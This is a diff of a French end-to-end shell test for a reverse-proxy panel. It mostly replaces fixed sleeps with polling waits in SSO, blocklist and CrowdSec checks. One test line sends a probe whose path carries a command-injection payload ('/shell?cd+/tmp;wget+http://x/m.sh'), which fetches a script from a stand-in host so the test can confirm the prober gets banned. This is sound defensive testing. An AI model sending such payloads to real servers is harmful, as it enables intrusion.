@@ -119,7 +119,7 @@ check "SSO : URL de retour = panel, secret non renvoyé, bouton annoncé" '{ gre
 
 echo "== Émetteur avec barre oblique finale (cas Authentik)"
 MOCK_PORT=9101 MOCK_ISSUER_SLASH=1 node tests/mock-idp.mjs > /tmp/e2e/idp2.log 2>&1 &
-sleep 1
+attends 'curl -s -o /dev/null http://127.0.0.1:9101/'
 check "test de découverte avec l'URL sans « / » final" '[[ $(api POST /api/settings/sso/test "{\"issuer\":\"http://127.0.0.1:9101\"}") == *"\"issuer\":\"http://127.0.0.1:9101/\""* ]]'
 api PUT /api/settings/sso '{"oidc":{"issuer":"http://127.0.0.1:9101"}}' > /dev/null
 A3=/tmp/e2e/adm3.jar; rm -f $A3
@@ -486,9 +486,11 @@ api PUT /api/settings/geo '{"mode":"off"}' >/dev/null
 
 echo "== Listes de blocage communautaires"
 api PUT /api/crowdsec/settings '{"customBlocklists":[{"name":"Liste de test","url":"http://127.0.0.1:9000/blocklist.txt"}]}' >/dev/null
-for i in $(seq 1 40); do [[ $(api GET /api/crowdsec | grep -o '"count":2') ]] && grep -q "45.83.64.10 1;" $NG/crowdsec/bans.conf 2>/dev/null && break; sleep 0.5; done; sleep 1
+for i in $(seq 1 40); do [[ $(api GET /api/crowdsec | grep -o '"count":2') ]] && grep -q "45.83.64.10 1;" $NG/crowdsec/bans.conf 2>/dev/null && break; sleep 0.5; done
+# Attend que nginx applique la liste : un seul refus obtenu ici, les compteurs vérifiés plus bas sont exacts
+attends '[[ $(from $BL open.test.lan /x) == 403 ]]'; BLOK=$?
 check "liste téléchargée : adresses locales/réservées écartées (2 entrées)" '[[ $(api GET /api/crowdsec | grep -o "\"label\":\"Liste de test\"[^}]*\"count\":[0-9]*" | grep -o "count\":[0-9]*") == "count\":2" ]]'
-check "liste de blocage : appliquée (HTTP, panel, streams), exceptions locales prioritaires" '{ grep -q "45.83.64.10 1;" $NG/crowdsec/bans.conf && grep -q "10.0.0.0/8 0;" $NG/crowdsec/bans.conf && ! grep -q "198.51.100.0/24 1;" $NG/crowdsec/bans.conf; } && { [[ $(from $BL open.test.lan /x) == 403 && $(from $BE open.test.lan /x) == 200 ]]; } && { [[ $(curl -s -o /dev/null -w "%{http_code}" --interface $BL http://$BL:8081/api/auth/status) == 403 ]]; } && { grep -q "deny 45.83.64.10;" $NG/crowdsec/stream-deny.conf; }'
+check "liste de blocage : appliquée (HTTP, panel, streams), exceptions locales prioritaires" '{ grep -q "45.83.64.10 1;" $NG/crowdsec/bans.conf && grep -q "10.0.0.0/8 0;" $NG/crowdsec/bans.conf && ! grep -q "198.51.100.0/24 1;" $NG/crowdsec/bans.conf; } && { [[ $BLOK == 0 && $(from $BE open.test.lan /x) == 200 ]]; } && { [[ $(curl -s -o /dev/null -w "%{http_code}" --interface $BL http://$BL:8081/api/auth/status) == 403 ]]; } && { grep -q "deny 45.83.64.10;" $NG/crowdsec/stream-deny.conf; }'
 attends '[[ $(api GET /api/crowdsec | grep -o "\"label\":\"Liste de test\"[^}]*\"blocked\":[0-9]*" | grep -o "[0-9]*$") -ge 1 ]]'
 check "requêtes refusées par la liste comptées" '[[ $(api GET /api/crowdsec | grep -o "\"label\":\"Liste de test\"[^}]*\"blocked\":[0-9]*" | grep -o "[0-9]*$") -ge 1 ]]'
 from $BL open.test.lan /y >/dev/null; attends '[[ $(api GET /api/crowdsec) == *"\"scenario\":\"blocklist\""*"\"blocked\":2"* ]]'
@@ -567,10 +569,10 @@ api DELETE /api/proxy-hosts/$CHAL >/dev/null
 
 echo "== Sonde sur le site par défaut (/shell, /includes/…)"
 from $PR inconnu.test.lan "/shell?cd+/tmp;wget+http://x/m.sh" >/dev/null
-for i in $(seq 1 30); do grep -q "$PR 1;" $NG/crowdsec/bans.conf 2>/dev/null && break; sleep 0.3; done; sleep 1
+for i in $(seq 1 30); do grep -q "$PR 1;" $NG/crowdsec/bans.conf 2>/dev/null && break; sleep 0.3; done
 check "/shell sur une adresse inconnue : banni dès la première sonde" '[[ $(api GET /api/crowdsec | node -pe "JSON.parse(require(\"fs\").readFileSync(0)).decisions.find(d=>d.ip===\"$PR\")?.scenario") == unknown-host-probe ]]'
 D1=$(api GET /api/proxy-hosts | node -pe "JSON.parse(require('fs').readFileSync(0)).find(h=>h.enabled!==false&&!h.forceSsl).domains[0]")
-check "puis refusé sur les vrais sites ($D1)" '[[ $(from $PR $D1 /) == 403 ]]'
+check "puis refusé sur les vrais sites ($D1)" 'attends "[[ \$(from $PR $D1 /) == 403 ]]"'
 PRID=$(api GET /api/crowdsec | node -pe "(JSON.parse(require('fs').readFileSync(0)).decisions.find(d=>d.ip==='$PR')||{}).id")
 [[ -n $PRID && $PRID != undefined ]] && api DELETE /api/crowdsec/decisions/$PRID >/dev/null
 echo "== Bouclier CrowdSec (blocage immédiat)"
@@ -667,7 +669,8 @@ echo "== Requêtes bloquées dans les statistiques"
 api POST /api/proxy-hosts '{"domains":"blk.test.lan","forwardHost":"127.0.0.1","forwardPort":9000,"geo":{"mode":"deny","countries":["FR"]}}' >/dev/null
 BLK=$(hid blk.test.lan)
 from $FR blk.test.lan /pays >/dev/null; from $BE blk.test.lan /servi >/dev/null
-BDID=$(api POST /api/crowdsec/decisions "{\"ip\":\"$BE\",\"reason\":\"e2e\",\"minutes\":5}" | node -pe "JSON.parse(require('fs').readFileSync(0)).id"); for i in $(seq 1 40); do grep -q "$BE 1;" $NG/crowdsec/bans.conf 2>/dev/null && break; sleep 0.3; done; sleep 1.5
+BDID=$(api POST /api/crowdsec/decisions "{\"ip\":\"$BE\",\"reason\":\"e2e\",\"minutes\":5}" | node -pe "JSON.parse(require('fs').readFileSync(0)).id"); for i in $(seq 1 40); do grep -q "$BE 1;" $NG/crowdsec/bans.conf 2>/dev/null && break; sleep 0.3; done
+attends '[[ $(from $BE open.test.lan /attente) == 403 ]]' # sur un autre hôte : les statistiques de blk restent exactes
 from $BE blk.test.lan /banni >/dev/null; sleep 0.5
 check "journal : causes geo et crowdsec enregistrées, requête servie sans cause, pas d alerte" '{ grep -q "\"/pays\".*\[Block geo\]" $RPM_LOG_DIR/proxy-host-${BLK}_access.log; } && { grep -q "\"/banni\".*\[Block crowdsec\]" $RPM_LOG_DIR/proxy-host-${BLK}_access.log; } && { grep -q "\"/servi\".*\[Block \]" $RPM_LOG_DIR/proxy-host-${BLK}_access.log; } && { ! grep -q "uninitialized \"rpm_block\"" $RPM_LOG_DIR/*_error.log; }'
 FB=$(node -e "console.log(encodeURIComponent(JSON.stringify([{field:'host',op:'eq',value:'proxy-host-$BLK'}])))")
